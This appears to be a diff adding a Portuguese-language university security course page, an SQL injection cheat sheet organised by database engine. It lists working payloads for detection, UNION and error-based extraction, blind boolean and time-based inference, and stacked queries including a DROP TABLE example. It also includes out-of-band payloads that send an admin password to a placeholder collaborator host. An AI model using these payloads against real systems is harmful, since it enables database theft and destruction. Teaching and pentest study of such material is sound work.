@@ -1,0 +1,349 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Cheatsheet — SQL Injection por SGBD</title>
+<script src="https://cdn.tailwindcss.com"></script>
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/katex.min.css">
+<script defer src="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/katex.min.js"></script>
+<script defer src="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/contrib/auto-render.min.js" onload="renderMathInElement(document.body, {delimiters: [{left: '$$', right: '$$', display: true}, {left: '$', right: '$', display: false}]});"></script>
+<style>
+/* Segurança da Informação — shared lesson stylesheet, Tufte-inspired */
+:root {
+  --ink: #1a1a1a;
+  --paper: #fdfbf7;
+  --rule: #d8d2c4;
+  --accent: #8a1f11;
+  --code-bg: #f4f1e8;
+  --muted: #6b6559;
+  --ok: #2f6f4e;
+  --bad: #b8341f;
+  --sans: -apple-system, "Segoe UI", Helvetica, Arial, sans-serif;
+  --serif: "Iowan Old Style", "Palatino Linotype", Palatino, Georgia, serif;
+  --mono: "SF Mono", Menlo, Consolas, monospace;
+}
+* { box-sizing: border-box; }
+body {
+  background: var(--paper);
+  color: var(--ink);
+  font-family: var(--serif);
+  font-size: 19px;
+  line-height: 1.55;
+  padding: 3rem 0 6rem;
+}
+h1, h2, h3 { font-family: var(--sans); font-weight: 700; line-height: 1.2; }
+h1 { font-size: 2.1rem; border-bottom: 3px solid var(--ink); padding-bottom: .4rem; margin-bottom: .3rem; }
+.kicker { font-family: var(--sans); text-transform: uppercase; letter-spacing: .08em; font-size: .78rem; color: var(--muted); margin-bottom: .4rem; }
+h2 { font-size: 1.4rem; margin-top: 2.4rem; border-bottom: 1px solid var(--rule); padding-bottom: .2rem; }
+h3 { font-size: 1.1rem; margin-top: 1.6rem; color: var(--accent); }
+p, li { max-width: 68ch; }
+p, ul, ol, blockquote, pre { margin: 0 0 1.15em; }
+ul, ol { padding-left: 1.4em; }
+ul { list-style: disc; }
+ol { list-style: decimal; }
+li { margin-bottom: .3em; }
+li > ul, li > ol { margin-top: .3em; margin-bottom: 0; }
+a { color: var(--accent); }
+code, pre { font-family: var(--mono); font-size: .88em; }
+code { background: var(--code-bg); padding: .1em .35em; border-radius: 3px; }
+pre { background: var(--code-bg); padding: 1rem; overflow-x: auto; border-left: 3px solid var(--accent); border-radius: 3px; }
+pre code { background: none; padding: 0; }
+blockquote { border-left: 3px solid var(--rule); margin-left: 0; padding-left: 1rem; color: var(--muted); font-style: italic; }
+.sidenote, .marginnote {
+  font-size: .9rem; line-height: 1.5; color: var(--muted); font-family: var(--sans);
+  border-left: 3px solid var(--accent); background: var(--code-bg);
+  padding: .7rem 1rem; border-radius: 4px; margin: 1rem 0;
+}
+table { border-collapse: collapse; width: 100%; margin: 1.2rem 0; font-size: .92rem; }
+th, td { border: 1px solid var(--rule); padding: .5rem .7rem; text-align: left; vertical-align: top; }
+th { background: var(--code-bg); font-family: var(--sans); }
+.callout {
+  border: 1px solid var(--rule); border-left: 4px solid var(--accent);
+  background: var(--code-bg); padding: .9rem 1.1rem; border-radius: 4px; margin: 1.4rem 0;
+}
+.callout.warn { border-left-color: #b8860b; }
+.callout.win { border-left-color: #2f6f4e; }
+.source { font-family: var(--sans); font-size: .8rem; color: var(--muted); }
+.nav {
+  font-family: var(--sans); font-size: .85rem; display: flex; justify-content: space-between;
+  border-top: 1px solid var(--rule); margin-top: 3rem; padding-top: 1rem; color: var(--muted);
+}
+.nav a { text-decoration: none; }
+.ask-teacher {
+  font-family: var(--sans); font-size: .85rem; color: var(--muted);
+  border: 1px dashed var(--rule); padding: .7rem 1rem; border-radius: 4px; margin-top: 2rem;
+}
+.quiz { border: 1px solid var(--rule); border-radius: 6px; padding: 1rem 1.2rem; margin: 1.4rem 0; background: #fff; }
+.quiz summary { font-family: var(--sans); cursor: pointer; font-weight: 600; }
+.quiz .answer { margin-top: .6rem; padding-top: .6rem; border-top: 1px dashed var(--rule); }
+
+
+/* --- exam-prep components (adotado do workspace de Machine Learning) --- */
+.toc { background: #f6f4ee; border: 1px solid var(--rule); border-radius: 6px; padding: 1rem 1.4rem; margin: 1.5rem 0; }
+.toc h3 { margin-top: 0; font-size: .8rem; text-transform: uppercase; letter-spacing: .04em; color: var(--muted); font-family: var(--sans); }
+.toc ol { margin: 0; padding-left: 1.2rem; }
+.toc li { margin-bottom: .2rem; }
+.steps { counter-reset: step; list-style: none; padding-left: 0; }
+.steps li { counter-increment: step; margin-bottom: .6rem; padding-left: 2.2rem; position: relative; }
+.steps li::before {
+  content: counter(step);
+  position: absolute; left: 0; top: 0;
+  width: 1.6rem; height: 1.6rem; border-radius: 50%;
+  background: var(--accent); color: #fff;
+  font-size: .8rem; font-weight: 700; font-family: var(--sans);
+  display: flex; align-items: center; justify-content: center;
+}
+.pegadinha { border-left: 3px solid var(--bad); padding-left: .8rem; margin: .8rem 0; font-size: .92rem; }
+.reconhecer { background: #eef6ee; border-left: 3px solid var(--ok); padding: .6rem .9rem; margin: .8rem 0; font-size: .92rem; border-radius: 4px; }
+.circulo { display: inline-block; border: 2px solid var(--accent); border-radius: 50%; padding: .05em .55em; font-weight: 700; line-height: 1.6; }
+.calc-problem { border: 1px solid var(--rule); border-radius: 6px; padding: 1rem 1.2rem; margin: 1.4rem 0; background: #fff; }
+.calc-problem .prompt { font-family: var(--sans); font-weight: 700; font-size: .88rem; color: var(--muted); margin-bottom: .6rem; }
+.calc-problem .origem { font-size: .85rem; color: var(--muted); font-style: italic; margin-bottom: .6rem; }
+.calc-problem .model-answer { font-size: .95rem; }
+</style>
+</head>
+<body>
+<nav id="teach-sidebar" class="fixed inset-y-0 left-0 z-50 hidden w-72 overflow-y-auto bg-neutral-900 px-3 py-4 lg:block">
+<div class="mb-4 px-2">
+<div class="text-[11px] font-semibold uppercase tracking-wider text-neutral-500">Segurança da Informação</div>
+<a href="../MISSION.md" class="text-[11px] text-neutral-500 hover:text-neutral-300">Mission / Resources &rarr;</a>
+</div>
+<div class="mb-1 px-2 text-[11px] font-semibold uppercase tracking-wider text-amber-500">AV1 — Aplicações Web</div>
+<a href="../lessons/0001-motivacao-panorama-seguranca-cibernetica.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">01. Motivação e panorama</a>
+
+<a href="../lessons/0002-protocolo-http.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">02. Protocolo HTTP</a>
+
+<a href="../lessons/0003-criptografia-simetrica.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">03. Criptografia simétrica</a>
+
+<a href="../lessons/0004-criptografia-assimetrica.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">04. Criptografia assimétrica</a>
+
+<a href="../lessons/0005-simetrica-vs-assimetrica-hibrido.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">05. Simétrica vs. assimétrica</a>
+
+<a href="../lessons/0006-tls-handshake-certificados.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">06. TLS: handshake e certificados</a>
+
+<a href="../lessons/0007-hsts-e-hardening-https.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">07. HSTS e hardening HTTPS</a>
+
+<a href="../lessons/0008-falhas-gerenciamento-sessao.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">08. Falhas de gerenciamento de sessão</a>
+
+<a href="../lessons/0009-falhas-mecanismo-autenticacao.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">09. Falhas de autenticação</a>
+
+<a href="../lessons/0010-falhas-controle-acesso.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">10. Falhas de controle de acesso</a>
+
+<a href="../lessons/0011-xss-parte-1-refletido-persistido.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">11. XSS — Parte 1</a>
+
+<a href="../lessons/0012-xss-parte-2-dom-based.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">12. XSS — Parte 2 (DOM)</a>
+
+<a href="../lessons/0013-csrf-e-cors.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">13. CSRF e CORS</a>
+
+<a href="../lessons/0014-sql-injection-parte-1-union-error.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">14. SQLi — Parte 1</a>
+
+<a href="../lessons/0015-sql-injection-parte-2-blind.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">15. SQLi — Parte 2 (Blind)</a>
+
+<a href="../lessons/0016-injecao-xml-xxe.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">16. Injeção de XML (XXE)</a>
+
+<div class="mb-1 mt-4 px-2 text-[11px] font-semibold uppercase tracking-wider text-neutral-500">AV2 — em breve</div>
+<p class="px-2 text-[12px] text-neutral-600 italic">Corrupção de memória fica para depois.</p>
+<div class="mb-1 mt-4 px-2 text-[11px] font-semibold uppercase tracking-wider text-sky-500">Simulados (V/F)</div>
+<a href="../simulados/simulado-2026-1.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">2026.1 (gabarito real)</a>
+
+<a href="../simulados/simulado-2025-2.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">2025.2 (gabarito oficial)</a>
+
+<a href="../simulados/simulado-2025-1.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">2025.1</a>
+
+<div class="mb-1 mt-4 px-2 text-[11px] font-semibold uppercase tracking-wider text-emerald-500">Referência rápida</div>
+<a href="http-taxonomia-vulnerabilidades-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">HTTP: taxonomia de vulnerabilidades</a>
+
+<a href="tls-https-hsts-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">TLS / HTTPS / HSTS</a>
+
+<a href="sessao-autenticacao-controle-acesso-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">Sessão / Auth / Controle de acesso</a>
+
+<a href="xss-cheat-sheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">XSS</a>
+
+<a href="csrf-cors-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">CSRF / CORS</a>
+
+<a href="sql-injection-cheatsheet.html" data-current='1' class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">SQL Injection</a>
+
+<a href="xxe-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">XXE</a>
+
+</nav>
+<button id="teach-sidebar-toggle" class="fixed left-3 top-3 z-50 rounded bg-neutral-900 px-3 py-2 text-xs text-white lg:hidden">&#9776; Lições</button>
+<script>
+(function(){
+  var sb = document.getElementById('teach-sidebar');
+  var btn = document.getElementById('teach-sidebar-toggle');
+  btn.addEventListener('click', function(){ sb.classList.toggle('hidden'); });
+  var here = location.pathname.split('/').pop();
+  document.querySelectorAll('#teach-sidebar a.sidebar-link').forEach(function(a){
+    var target = a.getAttribute('href').split('/').pop();
+    if (target === here) { a.classList.add('bg-neutral-700','text-white','font-semibold'); }
+  });
+})();
+</script>
+<div class="lg:pl-72"><div class="mx-auto max-w-[1100px] px-4 sm:px-8 lg:px-12">
+
+
+<div class="kicker">Referência rápida · AV1 · SQL Injection</div>
+<h1>SQL Injection — Cheatsheet por SGBD</h1>
+
+<p>Referência de sintaxe para uso durante prova ou pentest. Complementa <a href="../lessons/0014-sql-injection-parte-1-union-error.html">0012</a> e <a href="../lessons/0015-sql-injection-parte-2-blind.html">0013</a> — não repete a teoria, só a sintaxe concreta por SGBD.</p>
+
+<div class="callout warn">
+<strong>Nota de fidelidade à fonte:</strong> o slide oficial da disciplina (0x07-sqli.pdf) ilustra o protocolo aplicação↔SGBD usando exclusivamente MySQL (porta 3306, rótulo "MySQL Protocol" no diagrama) e não detalha payload nenhum específico de PostgreSQL, MSSQL, Oracle ou SQLite — as colunas desses SGBDs nesta referência vêm do PortSwigger SQL injection cheat sheet e de conhecimento geral, não do material da disciplina. O slide também não menciona <a href="#stacked-queries">stacked queries</a> em nenhum momento, nem como técnica própria nem como contraste com UNION — a seção correspondente abaixo é, igualmente, síntese de PortSwigger/OWASP, sem fonte local além da leitura indicada do WAHH (Capítulo 9, até a página 338).
+</div>
+
+<div class="toc">
+<h3>Nesta referência</h3>
+<ol>
+<li><a href="#payloads-deteccao">Payloads de detecção</a></li>
+<li><a href="#comentarios-sgbd">Comentários por SGBD</a></li>
+<li><a href="#union-attacks">UNION attacks por SGBD</a></li>
+<li><a href="#error-based">Error-based por SGBD</a></li>
+<li><a href="#boolean-based">Blind: boolean-based</a></li>
+<li><a href="#time-based">Blind: time-based por SGBD</a></li>
+<li><a href="#oast">Blind: OAST (out-of-band) por SGBD</a></li>
+<li><a href="#stacked-queries">Stacked queries — suporte por SGBD</a></li>
+</ol>
+</div>
+
+<div class="reconhecer">
+<strong>Como reconhecer qual técnica usar:</strong> resultado da query aparece na tela (mesmo que só um campo) &rarr; UNION-based. Nenhum resultado aparece, mas o SGBD devolve erro cru &rarr; error-based. Resposta muda de conteúdo/tamanho/status conforme a condição, sem erro visível &rarr; boolean-based (conditional response) ou conditional error (se só existir sinal de erro genérico). Nenhuma diferença de conteúdo nem erro, mas a query roda de forma síncrona &rarr; time-based. Nem tempo, nem conteúdo, nem erro mudam (execução assíncrona/fire-and-forget) &rarr; OAST.
+</div>
+
+<h2 id="payloads-deteccao">Payloads de detecção</h2>
+
+<table>
+<tr><th>Objetivo</th><th>Payload</th></tr>
+<tr><td>Confirmar injeção básica</td><td><code>'</code> (observar erro ou anomalia)</td></tr>
+<tr><td>Par booleano verdadeiro/falso</td><td><code>' OR '1'='1</code> vs. <code>' OR '1'='2</code></td></tr>
+<tr><td>Comentar resto da query</td><td><code>'--</code> (MySQL exige espaço após <code>--</code>), <code>'#</code> (só MySQL), <code>'/*</code></td></tr>
+<tr><td>Confirmar tipo numérico (sem aspas)</td><td><code>1 OR 1=1</code></td></tr>
+<tr><td>Forçar erro de conversão (error-based genérico)</td><td><code>' AND 1=CAST((SELECT @@version) AS int)--</code></td></tr>
+</table>
+
+<p>Em <code>admin<span class="circulo">'</span>--</code>, tudo antes do círculo é o valor que a aplicação espera (o nome de usuário); a partir dali é payload — a aspa fecha o literal de string da query original, e <code>--</code> comenta o restante.</p>
+
+<h2 id="comentarios-sgbd">Comentários por SGBD</h2>
+
+<table>
+<tr><th>SGBD</th><th>Sintaxe</th><th>Observação</th></tr>
+<tr><td>MySQL</td><td><code>-- </code> (com espaço), <code>#</code>, <code>/* */</code></td><td><code>--</code> sem espaço é ignorado por alguns parsers de driver</td></tr>
+<tr><td>PostgreSQL</td><td><code>-- </code>, <code>/* */</code></td><td>não suporta <code>#</code></td></tr>
+<tr><td>MSSQL</td><td><code>-- </code>, <code>/* */</code></td><td>não suporta <code>#</code></td></tr>
+<tr><td>Oracle</td><td><code>-- </code>, <code>/* */</code></td><td>não suporta <code>#</code>; toda query sem tabela precisa de <code>FROM dual</code></td></tr>
+</table>
+
+<h2 id="union-attacks">UNION attacks por SGBD</h2>
+
+<h3>Determinar número de colunas</h3>
+<pre><code>' ORDER BY 1--
+' ORDER BY 2--
+' ORDER BY N--   (incrementar até erro "unknown column"/"invalid column")
+
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--   (incrementar até deixar de dar erro de contagem)</code></pre>
+<p class="source">Oracle: <code>' UNION SELECT NULL FROM dual--</code> (obrigatório referenciar <code>dual</code> sem tabela real).</p>
+
+<h3>Concatenação de string (para extrair múltiplos valores em uma coluna)</h3>
+<table>
+<tr><th>SGBD</th><th>Sintaxe</th></tr>
+<tr><td>MySQL</td><td><code>CONCAT(a, 0x3a, b)</code> ou <code>CONCAT(a,':',b)</code></td></tr>
+<tr><td>PostgreSQL</td><td><code>a || ':' || b</code></td></tr>
+<tr><td>MSSQL</td><td><code>a + ':' + b</code></td></tr>
+<tr><td>Oracle</td><td><code>a || ':' || b</code></td></tr>
+</table>
+
+<h3>Enumerar schema (tabelas e colunas)</h3>
+<table>
+<tr><th>SGBD</th><th>Fonte de metadados</th></tr>
+<tr><td>MySQL / MSSQL / PostgreSQL</td><td><code>information_schema.tables</code>, <code>information_schema.columns</code></td></tr>
+<tr><td>Oracle</td><td><code>all_tables</code>, <code>all_tab_columns</code> (ou <code>user_tables</code>/<code>user_tab_columns</code> se restrito ao próprio schema)</td></tr>
+<tr><td>SQLite</td><td><code>sqlite_master</code> (coluna <code>sql</code> traz o DDL completo da tabela)</td></tr>
+</table>
+
+<h3>Versão / usuário atual do banco</h3>
+<table>
+<tr><th>SGBD</th><th>Versão</th><th>Usuário</th></tr>
+<tr><td>MySQL</td><td><code>@@version</code></td><td><code>user()</code>, <code>current_user()</code></td></tr>
+<tr><td>PostgreSQL</td><td><code>version()</code></td><td><code>current_user</code></td></tr>
+<tr><td>MSSQL</td><td><code>@@version</code></td><td><code>SUSER_SNAME()</code>, <code>current_user</code></td></tr>
+<tr><td>Oracle</td><td><code>SELECT banner FROM v$version</code></td><td><code>USER</code> (pseudocoluna)</td></tr>
+</table>
+
+<h2 id="error-based">Error-based por SGBD</h2>
+<table>
+<tr><th>SGBD</th><th>Técnica</th></tr>
+<tr><td>MySQL</td><td><code>extractvalue(1, concat(0x7e,(subquery)))</code>; <code>updatexml(1, concat(0x7e,(subquery)), 1)</code>; histórico: <code>exp(~(SELECT * FROM (SELECT version())x))</code> (overflow, versões antigas)</td></tr>
+<tr><td>PostgreSQL</td><td><code>CAST((subquery) AS int)</code> — erro de conversão ecoa o valor no texto</td></tr>
+<tr><td>MSSQL</td><td><code>CONVERT(int, (subquery))</code></td></tr>
+<tr><td>Oracle</td><td><code>CTXSYS.DRITHSX.SN(1,(subquery))</code>; <code>UTL_INADDR.get_host_name((subquery))</code></td></tr>
+</table>
+
+<h2 id="boolean-based">Blind: boolean-based</h2>
+<p>Genérico (funciona nos quatro SGBDs, ajustando <code>SUBSTRING</code>/<code>SUBSTR</code>):</p>
+<pre><code>' AND SUBSTRING((SELECT password FROM users WHERE username='admin'),1,1)='a
+' AND (SELECT CASE WHEN (condição) THEN 1/0 ELSE 'a' END)='a   -- conditional error</code></pre>
+<p class="source">Oracle e PostgreSQL usam <code>SUBSTR</code> em vez de <code>SUBSTRING</code> em versões mais antigas; ambas as formas costumam existir nas versões atuais dos quatro SGBDs.</p>
+
+<ol class="steps">
+<li>Confirme o oráculo com <code>AND 1=1</code> (verdadeiro) vs. <code>AND 1=2</code> (falso) no mesmo parâmetro.</li>
+<li>Busca binária sobre o comprimento: <code>LENGTH(coluna) &gt; mid</code>.</li>
+<li>Busca binária sobre cada caractere: <code>SUBSTRING(coluna,pos,1) &gt; CHAR(mid)</code> (ou <code>SUBSTR</code>/<code>ASCII()</code> conforme o SGBD).</li>
+<li>Repita posição a posição até reconstruir a string.</li>
+</ol>
+
+<h2 id="time-based">Blind: time-based por SGBD</h2>
+<table>
+<tr><th>SGBD</th><th>Payload</th></tr>
+<tr><td>MySQL</td><td><code>' AND IF(condição, SLEEP(5), 0)--</code></td></tr>
+<tr><td>PostgreSQL</td><td><code>'||(SELECT CASE WHEN (condição) THEN pg_sleep(5) ELSE pg_sleep(0) END)--</code></td></tr>
+<tr><td>MSSQL</td><td><code>'; IF (condição) WAITFOR DELAY '0:0:5'--</code></td></tr>
+<tr><td>Oracle</td><td><code>' AND (SELECT CASE WHEN (condição) THEN DBMS_LOCK.SLEEP(5) ELSE NULL END FROM dual) IS NULL--</code> (requer privilégio; alternativa sem privilégio: join pesado/cartesiano como delay artesanal)</td></tr>
+</table>
+
+<ol class="steps">
+<li>Confirme delay incondicional (<code>SLEEP(5)</code> puro) antes de condicionar — isola "o delay existe" de "a condição está certa".</li>
+<li>Envolva em <code>CASE WHEN condição THEN delay ELSE delay(0) END</code> (sintaxe varia por SGBD — ver tabela acima).</li>
+<li>Defina threshold com margem acima da latência basal medida sem payload.</li>
+<li>Confirme cada "verdadeiro" com uma segunda requisição antes de aceitar, para reduzir falso positivo por jitter.</li>
+</ol>
+
+<h2 id="oast">Blind: OAST (out-of-band) por SGBD</h2>
+<table>
+<tr><th>SGBD</th><th>Payload</th><th>Protocolo de saída</th></tr>
+<tr><td>MSSQL</td><td><code>exec master..xp_dirtree '//SUBDOMAIN.collab.net/a'</code></td><td>DNS + tentativa SMB</td></tr>
+<tr><td>MSSQL (exfiltração)</td><td><code>declare @p varchar(1024); set @p=(SELECT password FROM users WHERE username='admin'); exec('master..xp_dirtree "//'+@p+'.SUBDOMAIN.collab.net/a"')</code></td><td>DNS (dado no subdomínio)</td></tr>
+<tr><td>Oracle</td><td><code>SELECT extractvalue(xmltype('&lt;!DOCTYPE r [ &lt;!ENTITY % e SYSTEM "http://SUBDOMAIN.collab.net/"&gt; %e;]&gt;'),'/l') FROM dual</code></td><td>HTTP/DNS via parser XML interno (XXE-like)</td></tr>
+<tr><td>Oracle (alternativa)</td><td><code>UTL_HTTP.request('http://SUBDOMAIN.collab.net/')</code>; <code>UTL_INADDR.get_host_address('SUBDOMAIN.collab.net')</code></td><td>HTTP / DNS</td></tr>
+<tr><td>MySQL (Windows only)</td><td><code>LOAD_FILE('\\\\SUBDOMAIN.collab.net\\a')</code></td><td>DNS + SMB (via API CreateFile do Windows); requer <code>FILE</code> privilege e <code>secure_file_priv</code> permissivo</td></tr>
+</table>
+
+<div class="callout warn">
+Payloads de OAST acima usam placeholder <code>SUBDOMAIN.collab.net</code> — na prática, gerado por ferramenta (Burp Collaborator, interactsh) como subdomínio único por teste, para correlacionar a interação de rede recebida com o payload exato que a disparou.
+</div>
+
+<h2 id="stacked-queries">Stacked queries — suporte por SGBD</h2>
+<p class="source">Não coberto pelo slide oficial da disciplina (0x07-sqli.pdf não menciona stacked/batched queries) — síntese de PortSwigger/OWASP.</p>
+<table>
+<tr><th>SGBD</th><th>Suporta <code>;</code> para múltiplas instruções?</th></tr>
+<tr><td>MSSQL</td><td>Sim, nativamente</td></tr>
+<tr><td>PostgreSQL</td><td>Sim, se o driver/API permitir múltiplos statements na mesma chamada</td></tr>
+<tr><td>MySQL</td><td>Não por padrão via a maioria das APIs (bibliotecas como <code>mysqli</code>/PDO em modo padrão desabilitam multi-statement)</td></tr>
+<tr><td>Oracle</td><td>Não em <code>SELECT</code> direto; requer PL/SQL block (<code>BEGIN ... END;</code>)</td></tr>
+</table>
+
+<div class="pegadinha">
+<strong>Pegadinha:</strong> <code>UNION SELECT</code> nunca é stacked query — é uma única instrução <code>SELECT</code> combinada. Só use payloads com <code>;</code> para múltiplas instruções quando a tabela acima confirmar suporte no SGBD/driver-alvo; em MySQL via API padrão, <code>'; DROP TABLE users--</code> tipicamente falha silenciosamente ou gera erro de sintaxe, não uma segunda instrução executada.
+</div>
+
+<p class="source">Fontes primárias: PortSwigger <a href="https://portswigger.net/web-security/sql-injection/cheat-sheet" target="_blank" rel="noopener">SQL injection cheat sheet</a> (referência oficial usada como base de organização desta página); OWASP <a href="https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html" target="_blank" rel="noopener">SQL Injection Prevention Cheat Sheet</a> para mitigação. Leitura oficial da disciplina (slide 0x07-sqli.pdf): <em>The Web Application Hacker's Handbook</em>, 2ª edição, Stuttard &amp; Pinto — Capítulo 9, até a página 338 (cobre MySQL/Oracle/MSSQL/PostgreSQL com mais profundidade que o slide, mas a extensão exata do que está dentro das 338 páginas indicadas não foi verificada linha a linha — tratar esta referência de página como escopo aproximado, não garantia de cobertura de cada payload aqui listado).</p>
+
+<div class="nav">
+<a href="../lessons/0014-sql-injection-parte-1-union-error.html">&larr; 0012 · SQL Injection Parte 1</a>
+<a href="../lessons/0015-sql-injection-parte-2-blind.html">0013 · SQL Injection Parte 2 &rarr;</a>
+</div>
+
+</div>
+</div>
+</body>
+</html>
